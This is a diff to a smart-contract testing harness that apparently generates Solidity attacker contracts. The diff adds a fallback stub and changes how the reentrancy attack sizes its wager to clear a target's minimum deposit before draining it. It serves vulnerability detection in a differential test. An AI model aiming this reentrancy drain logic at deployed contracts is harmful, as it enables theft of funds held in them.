@@ -404,6 +404,18 @@ _RECEIVE_HELPER = """
     /// be demonstrated -- on `EtherLotto`, `bank.transfer(FEE_AMOUNT)` pays the deployer
     /// and takes the whole payout path down with it.
     receive() external payable {}
+
+    /// And it stands in for the contract under test's dependencies.
+    ///
+    /// Constructor address arguments are filled with `address(this)`, which is what
+    /// makes the harness the owner and lets ownership-guarded exploits be posed at all.
+    /// The same argument is often a *collaborator* rather than an owner --
+    /// `U_BANK(address log)` keeps a `LogFile` it calls on every deposit -- and a typed
+    /// call into a contract without that function reverts, taking `Put` down with it and
+    /// leaving the actor unable to fund itself. Answering any unknown selector makes the
+    /// harness a usable stub without giving up ownership. Both contracts are stubbed
+    /// identically, so the differential comparison is unaffected.
+    fallback() external payable {}
 """
 
 _LOG_HELPER = """
@@ -1005,13 +1017,32 @@ contract Attacker {
     /// Under CEI the re-entrant `claim()` finds the balance already zeroed and reverts,
     /// so `reentered` stays false however much legitimate yield the outer call paid out.
     /// Neither half needs per-contract knowledge, and both work on any compiler version.
+    /// The default wager first, then one sized to whatever minimum the target enforces.
+    ///
+    /// Order matters and the obvious order is wrong. Deriving the stake from storage and
+    /// using it *instead of* the default overshoots on any pool-shaped contract: the
+    /// qualifying slot is `totalDeposits`, the attacker matches the entire pool, and a
+    /// proportional payout leaves it no profit to show. Both `Vault` and `Staking`
+    /// stopped being exploitable that way. Trying 1 ether first keeps every contract
+    /// that already worked, and the escalation only has to rescue the ones with a
+    /// genuine floor, like U_BANK's `MinSum`.
     function attack(address t, uint256[] memory hint) external payable returns (bool) {
+        uint256[2] memory wagers = [uint256(1 ether), _threshold(hint)];
+        for (uint256 w = 0; w < wagers.length; ++w) {
+            if (wagers[w] == 0 || wagers[w] > address(this).balance) continue;
+            if (w > 0 && wagers[w] == wagers[0]) continue;      // nothing new to try
+            if (_tryWager(t, wagers[w])) return true;
+        }
+        return false;
+    }
+
+    function _tryWager(address t, uint256 wager) internal returns (bool) {
         target = t;
         depth = 0;
         reentered = false;
         uint256 before = address(this).balance;
 
-        (bool ok, ) = t.call{value: _stake(hint)}(__FUND_CALL__);
+        (bool ok, ) = t.call{value: wager}(__FUND_CALL__);
         _tick();          // a time-locked deposit needs a second to pass before it opens
         if (!ok) return false;
         (ok, ) = t.call(__DRAIN_CALL__);
@@ -1463,12 +1494,21 @@ _ARRAY_HELPERS = """
     /// the target's first storage words and hands them to every actor. Values above 100
     /// ether are ignored, since a slot that large is far more likely to be a balance, a
     /// supply or a packed word than a minimum anyone must meet.
-    function _stake(uint256[] memory hint) internal view returns (uint256 amount) {
-        amount = 1 ether;
+    function _threshold(uint256[] memory hint) internal view returns (uint256 amount) {
+        // The *smallest* threshold that still clears the default, not the largest.
+        //
+        // Taking the largest plausible slot overshoots badly: on a staking pool the
+        // biggest slot is `totalStaked`, so the attacker matched the entire pool, and a
+        // proportional payout then left it no profit to show. The point is to clear a
+        // minimum like U_BANK's `MinSum`, and the smallest qualifying value does that
+        // while staying close to the 1 ether default that already worked.
+        amount = 0;
         for (uint256 i = 0; i < hint.length; ++i) {
-            if (hint[i] >= amount && hint[i] <= 100 ether) amount = hint[i] + 1 wei;
+            if (hint[i] >= 1 ether && hint[i] <= 100 ether) {
+                if (amount == 0 || hint[i] < amount) amount = hint[i] + 1 wei;
+            }
         }
-        if (amount > address(this).balance) amount = address(this).balance;
+        if (amount > address(this).balance) amount = 0;   // cannot afford it
     }
 """
 
